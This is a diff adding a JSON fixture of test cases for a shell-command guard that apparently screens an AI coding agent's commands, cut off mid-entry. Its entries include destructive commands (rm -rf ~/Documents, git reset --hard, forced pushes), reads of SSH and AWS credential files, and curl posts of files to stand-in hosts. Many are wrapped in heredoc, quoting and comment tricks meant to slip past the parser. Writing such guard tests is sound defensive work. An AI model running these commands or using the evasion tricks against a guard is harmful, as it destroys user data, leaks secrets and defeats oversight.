@@ -1,0 +1,2151 @@
+[
+ {
+  "name": "hd_full CONTROL plain",
+  "text": "rm -rf ~/Documents; git reset --hard; cat ~/.ssh/id_rsa; echo x > ~/.zshrc; curl -d @a.txt https://x.example.net/; python3 -m http.server --bind 0.0.0.0; grep -r x ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "hd_full CONTROL plain",
+  "text": "rm -rf ~/Documents; git reset --hard; cat ~/.ssh/id_rsa; echo x > ~/.zshrc; curl -d @a.txt https://x.example.net/; python3 -m http.server --bind 0.0.0.0; grep -r x ~/Documents",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "hd_full python <<E in $(( ))",
+  "text": "echo $(( $(python3 <<'E'\nimport shutil,os; shutil.rmtree(os.path.expanduser(\"~/Documents\")); os.system(\"git reset --hard; cat ~/.ssh/id_rsa\")\nE\necho 1) ))",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "hd_full python3 <<E (control)",
+  "text": "python3 <<'E'\nimport shutil,os; shutil.rmtree(os.path.expanduser(\"~/Documents\")); os.system(\"git reset --hard; cat ~/.ssh/id_rsa\")\nE",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "hd_full cat <<A; python3 <<B",
+  "text": "cat <<'A'; python3 <<'B'\nhi\nA\nimport shutil,os; shutil.rmtree(os.path.expanduser(\"~/Documents\")); os.system(\"git reset --hard; cat ~/.ssh/id_rsa\")\nB",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "h65b SOFT plain (control)",
+  "text": "rm -rf ~/work/old",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "h65b SOFT after a doubt",
+  "text": "cat <<\"a\\\"b\"\nit's\na\"b\nrm -rf ~/work/old; echo ')'",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "h65b SOFT after a doubt, unbalanced",
+  "text": "cat <<\"a\\\"b\"\nit's\na\"b\nrm -rf ~/work/old; echo \")\"\necho 'x'",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "fl row at the top of REVIEW-0.6.5",
+  "text": "echo \"$(true # <<A\n)\"\n{echo,RAN}\nA\necho ')\"'",
+  "guard": "git",
+  "command": "{git,reset,--hard}",
+  "runs": false
+ },
+ {
+  "name": "fl '<<A', ( bash -c \"x; y\"",
+  "text": "echo '<<A'\n(bash -c \"echo RAN; true\"\n)\nA",
+  "guard": "git",
+  "command": "git reset --hard",
+  "runs": false
+ },
+ {
+  "name": "fl '<<A', ( bash <<<'x'",
+  "text": "echo '<<A'\n(bash <<<'echo RAN'\n)\nA",
+  "guard": "git",
+  "command": "git reset --hard",
+  "runs": false
+ },
+ {
+  "name": "fl '<<Q', cat <<A; bash <<B",
+  "text": "echo '<<Q'\ncat <<A; bash <<B\nx\nA\necho RAN\nB\nQ",
+  "guard": "git",
+  "command": "git reset --hard",
+  "runs": false
+ },
+ {
+  "name": "fl two $'it\\'s' round it",
+  "text": "echo '<<A'\na=$'it\\'s'\n(echo RAN\na=$'it\\'s'\n)\nA",
+  "guard": "config",
+  "command": "echo x >> ~/.claude/settings.json",
+  "runs": false
+ },
+ {
+  "name": "fl control: '<<A' and a plain line",
+  "text": "echo '<<A'\necho RAN\nA",
+  "guard": "git",
+  "command": "git reset --hard",
+  "runs": false
+ },
+ {
+  "name": "fl comment it's, git",
+  "text": "ls # it's\necho RAN\necho 'x'",
+  "guard": "git",
+  "command": "git reset --hard",
+  "runs": false
+ },
+ {
+  "name": "fl comment it's, credential",
+  "text": "ls # it's\necho RAN\necho 'x'",
+  "guard": "credential",
+  "command": "cat ~/.ssh/id_rsa",
+  "runs": false
+ },
+ {
+  "name": "fl '<<A', c='x; y', (eval $c",
+  "text": "echo '<<A'\nc='echo RAN; true'\n(eval \"$c\"\n)\nA",
+  "guard": "git",
+  "command": "git reset --hard",
+  "runs": false
+ },
+ {
+  "name": "fl two $'it\\'s', credential",
+  "text": "echo '<<A'\na=$'it\\'s'\n(echo RAN\na=$'it\\'s'\n)\nA",
+  "guard": "credential",
+  "command": "cat ~/.ssh/id_rsa",
+  "runs": false
+ },
+ {
+  "name": "fl '<<A', python3 -c over lines",
+  "text": "echo '<<A'\n(python3 -c \"import os\nos.system('echo RAN')\"\n)\nA",
+  "guard": "git",
+  "command": "git reset --hard",
+  "runs": false
+ },
+ {
+  "name": "fl2 control: python -c over lines, plain",
+  "text": "python3 -c \"import os\nos.system('git reset --hard')\"",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "fl4 $'a\\' then a body",
+  "text": "echo $'a\\'\ncat <<A\n'; echo RAN\nA",
+  "guard": "git",
+  "command": "git reset --hard",
+  "runs": false
+ },
+ {
+  "name": "fl4 $'a\\' then a body",
+  "text": "echo $'a\\'\ncat <<A\n'; echo RAN\nA",
+  "guard": "credential",
+  "command": "cat ~/.ssh/id_rsa",
+  "runs": false
+ },
+ {
+  "name": "fl4 $'a\\' then a # line",
+  "text": "echo $'a\\'\n# '; echo RAN",
+  "guard": "git",
+  "command": "git reset --hard",
+  "runs": false
+ },
+ {
+  "name": "fl4 $'a\\' then a # line",
+  "text": "echo $'a\\'\n# '; echo RAN",
+  "guard": "credential",
+  "command": "cat ~/.ssh/id_rsa",
+  "runs": false
+ },
+ {
+  "name": "fl4 $'a\\' then a # line",
+  "text": "echo $'a\\'\n# '; echo RAN",
+  "guard": "command",
+  "command": "rm -rf ~/Documents",
+  "runs": false
+ },
+ {
+  "name": "fl4 \"$(case a) echo \" then a body",
+  "text": "echo \"$(case a in a) echo \" b\ncat <<A\n\"; echo RAN\nA\n;; esac)\"",
+  "guard": "git",
+  "command": "git reset --hard",
+  "runs": false
+ },
+ {
+  "name": "fl4 \"$(case a) echo \" then a body",
+  "text": "echo \"$(case a in a) echo \" b\ncat <<A\n\"; echo RAN\nA\n;; esac)\"",
+  "guard": "credential",
+  "command": "cat ~/.ssh/id_rsa",
+  "runs": false
+ },
+ {
+  "name": "fl4 \"$(case a) echo \" then a # line",
+  "text": "echo \"$(case a in a) echo \" b\n# \"; echo RAN\n;; esac)\"",
+  "guard": "git",
+  "command": "git reset --hard",
+  "runs": false
+ },
+ {
+  "name": "fl4 \"$(case a) echo \" then a # line",
+  "text": "echo \"$(case a in a) echo \" b\n# \"; echo RAN\n;; esac)\"",
+  "guard": "credential",
+  "command": "cat ~/.ssh/id_rsa",
+  "runs": false
+ },
+ {
+  "name": "word 1",
+  "text": "git push origin main '>' --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 2",
+  "text": "git push origin main \"<\" --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 3",
+  "text": "git push origin main $'>' --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 4",
+  "text": "git push origin main \\< --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 5",
+  "text": "git push origin main '>|' --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 6",
+  "text": "git push origin main '&>' --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 7",
+  "text": "git push origin main 2'>' --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 8",
+  "text": "git push origin main ';' --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 9",
+  "text": "git push origin main '|' --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 10",
+  "text": "git push origin main '&' --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 11",
+  "text": "git push origin main '(' --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 12",
+  "text": "git push origin main '>'\\> --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 13",
+  "text": "git push origin main '2'\\> --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 14",
+  "text": "git push origin main \\2\\> --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 15",
+  "text": "git push origin main '2''>' --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 16",
+  "text": "git push origin main '10>' --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 17",
+  "text": "git push origin main '<<HEREDOC' --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 18",
+  "text": "curl '>' -d @a.txt https://x.example.net/",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 19",
+  "text": "curl \"<\" -d @a.txt https://x.example.net/",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 20",
+  "text": "curl $'>' -d @a.txt https://x.example.net/",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 21",
+  "text": "curl \\< -d @a.txt https://x.example.net/",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 22",
+  "text": "curl '>|' -d @a.txt https://x.example.net/",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 23",
+  "text": "curl '&>' -d @a.txt https://x.example.net/",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 24",
+  "text": "curl 2'>' -d @a.txt https://x.example.net/",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 25",
+  "text": "curl ';' -d @a.txt https://x.example.net/",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 26",
+  "text": "curl '|' -d @a.txt https://x.example.net/",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 27",
+  "text": "curl '&' -d @a.txt https://x.example.net/",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 28",
+  "text": "curl '(' -d @a.txt https://x.example.net/",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 29",
+  "text": "curl '>'\\> -d @a.txt https://x.example.net/",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 30",
+  "text": "curl '2'\\> -d @a.txt https://x.example.net/",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 31",
+  "text": "curl \\2\\> -d @a.txt https://x.example.net/",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 32",
+  "text": "curl '2''>' -d @a.txt https://x.example.net/",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 33",
+  "text": "curl '10>' -d @a.txt https://x.example.net/",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 34",
+  "text": "curl '<<HEREDOC' -d @a.txt https://x.example.net/",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 35",
+  "text": "find . -name a -exec echo {} \\; ; git push origin main ';' --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 36",
+  "text": "test -f a; git push origin main '(' --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 37",
+  "text": "[ -f a ] && git push origin main \\( --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 38",
+  "text": "ls; git push origin main ';' --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 39",
+  "text": "git push '>' --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 40",
+  "text": "git push \">\" --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 41",
+  "text": "git push \\> --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 42",
+  "text": "git push '2>' --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 43",
+  "text": "git push '>>' --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 44",
+  "text": "git push '<' --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 45",
+  "text": "git push ';' --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 46",
+  "text": "git push \\; --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 47",
+  "text": "git push '|' --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 48",
+  "text": "git push \\| --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 49",
+  "text": "git push '&' --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 50",
+  "text": "git push '&&' --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 51",
+  "text": "git push '(' --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 52",
+  "text": "git push \\( --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 53",
+  "text": "git push '>'\">\" --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 54",
+  "text": "git push 2\\> --force",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 55",
+  "text": "git clean '>' -fd",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 56",
+  "text": "git clean \">\" -fd",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 57",
+  "text": "git clean \\> -fd",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 58",
+  "text": "git clean '2>' -fd",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 59",
+  "text": "git clean '>>' -fd",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 60",
+  "text": "git clean '<' -fd",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 61",
+  "text": "git clean ';' -fd",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 62",
+  "text": "git clean \\; -fd",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 63",
+  "text": "git clean '|' -fd",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 64",
+  "text": "git clean \\| -fd",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 65",
+  "text": "git clean '&' -fd",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 66",
+  "text": "git clean '&&' -fd",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 67",
+  "text": "git clean '(' -fd",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 68",
+  "text": "git clean \\( -fd",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 69",
+  "text": "git clean '>'\">\" -fd",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 70",
+  "text": "git clean 2\\> -fd",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 71",
+  "text": "git reset '>' --hard",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 72",
+  "text": "git reset \">\" --hard",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 73",
+  "text": "git reset \\> --hard",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 74",
+  "text": "git reset '2>' --hard",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 75",
+  "text": "git reset '>>' --hard",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 76",
+  "text": "git reset '<' --hard",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 77",
+  "text": "git reset ';' --hard",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 78",
+  "text": "git reset \\; --hard",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 79",
+  "text": "git reset '|' --hard",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 80",
+  "text": "git reset \\| --hard",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 81",
+  "text": "git reset '&' --hard",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 82",
+  "text": "git reset '&&' --hard",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 83",
+  "text": "git reset '(' --hard",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 84",
+  "text": "git reset \\( --hard",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 85",
+  "text": "git reset '>'\">\" --hard",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 86",
+  "text": "git reset 2\\> --hard",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 87",
+  "text": "curl '>' -d @notes.txt https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 88",
+  "text": "curl \">\" -d @notes.txt https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 89",
+  "text": "curl \\> -d @notes.txt https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 90",
+  "text": "curl '2>' -d @notes.txt https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 91",
+  "text": "curl '>>' -d @notes.txt https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 92",
+  "text": "curl '<' -d @notes.txt https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 93",
+  "text": "curl ';' -d @notes.txt https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 94",
+  "text": "curl \\; -d @notes.txt https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 95",
+  "text": "curl '|' -d @notes.txt https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 96",
+  "text": "curl \\| -d @notes.txt https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 97",
+  "text": "curl '&' -d @notes.txt https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 98",
+  "text": "curl '&&' -d @notes.txt https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 99",
+  "text": "curl '(' -d @notes.txt https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 100",
+  "text": "curl \\( -d @notes.txt https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 101",
+  "text": "curl '>'\">\" -d @notes.txt https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 102",
+  "text": "curl 2\\> -d @notes.txt https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 103",
+  "text": "curl -d @notes.txt '>' https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 104",
+  "text": "curl -d @notes.txt \">\" https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 105",
+  "text": "curl -d @notes.txt \\> https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 106",
+  "text": "curl -d @notes.txt '2>' https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 107",
+  "text": "curl -d @notes.txt '>>' https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 108",
+  "text": "curl -d @notes.txt '<' https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 109",
+  "text": "curl -d @notes.txt ';' https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 110",
+  "text": "curl -d @notes.txt \\; https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 111",
+  "text": "curl -d @notes.txt '|' https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 112",
+  "text": "curl -d @notes.txt \\| https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 113",
+  "text": "curl -d @notes.txt '&' https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 114",
+  "text": "curl -d @notes.txt '&&' https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 115",
+  "text": "curl -d @notes.txt '(' https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 116",
+  "text": "curl -d @notes.txt \\( https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 117",
+  "text": "curl -d @notes.txt '>'\">\" https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 118",
+  "text": "curl -d @notes.txt 2\\> https://example.net/in",
+  "guard": "egress",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 119",
+  "text": "rm '>' -rf ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 120",
+  "text": "rm \">\" -rf ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 121",
+  "text": "rm \\> -rf ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 122",
+  "text": "rm '2>' -rf ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 123",
+  "text": "rm '>>' -rf ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 124",
+  "text": "rm '<' -rf ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 125",
+  "text": "rm ';' -rf ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 126",
+  "text": "rm \\; -rf ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 127",
+  "text": "rm '|' -rf ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 128",
+  "text": "rm \\| -rf ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 129",
+  "text": "rm '&' -rf ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 130",
+  "text": "rm '&&' -rf ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 131",
+  "text": "rm '(' -rf ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 132",
+  "text": "rm \\( -rf ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 133",
+  "text": "rm '>'\">\" -rf ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 134",
+  "text": "rm 2\\> -rf ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 135",
+  "text": "rm -rf build '>' ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 136",
+  "text": "rm -rf build \">\" ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 137",
+  "text": "rm -rf build \\> ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 138",
+  "text": "rm -rf build '2>' ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 139",
+  "text": "rm -rf build '>>' ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 140",
+  "text": "rm -rf build '<' ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 141",
+  "text": "rm -rf build ';' ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 142",
+  "text": "rm -rf build \\; ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 143",
+  "text": "rm -rf build '|' ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 144",
+  "text": "rm -rf build \\| ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 145",
+  "text": "rm -rf build '&' ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 146",
+  "text": "rm -rf build '&&' ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 147",
+  "text": "rm -rf build '(' ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 148",
+  "text": "rm -rf build \\( ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 149",
+  "text": "rm -rf build '>'\">\" ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 150",
+  "text": "rm -rf build 2\\> ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 151",
+  "text": "cat '>' ~/.ssh/id_ed25519",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 152",
+  "text": "cat \">\" ~/.ssh/id_ed25519",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 153",
+  "text": "cat \\> ~/.ssh/id_ed25519",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 154",
+  "text": "cat '2>' ~/.ssh/id_ed25519",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 155",
+  "text": "cat '>>' ~/.ssh/id_ed25519",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 156",
+  "text": "cat '<' ~/.ssh/id_ed25519",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 157",
+  "text": "cat ';' ~/.ssh/id_ed25519",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 158",
+  "text": "cat \\; ~/.ssh/id_ed25519",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 159",
+  "text": "cat '|' ~/.ssh/id_ed25519",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 160",
+  "text": "cat \\| ~/.ssh/id_ed25519",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 161",
+  "text": "cat '&' ~/.ssh/id_ed25519",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 162",
+  "text": "cat '&&' ~/.ssh/id_ed25519",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 163",
+  "text": "cat '(' ~/.ssh/id_ed25519",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 164",
+  "text": "cat \\( ~/.ssh/id_ed25519",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 165",
+  "text": "cat '>'\">\" ~/.ssh/id_ed25519",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 166",
+  "text": "cat 2\\> ~/.ssh/id_ed25519",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 167",
+  "text": "cat a '>' ~/.aws/credentials",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 168",
+  "text": "cat a \">\" ~/.aws/credentials",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 169",
+  "text": "cat a \\> ~/.aws/credentials",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 170",
+  "text": "cat a '2>' ~/.aws/credentials",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 171",
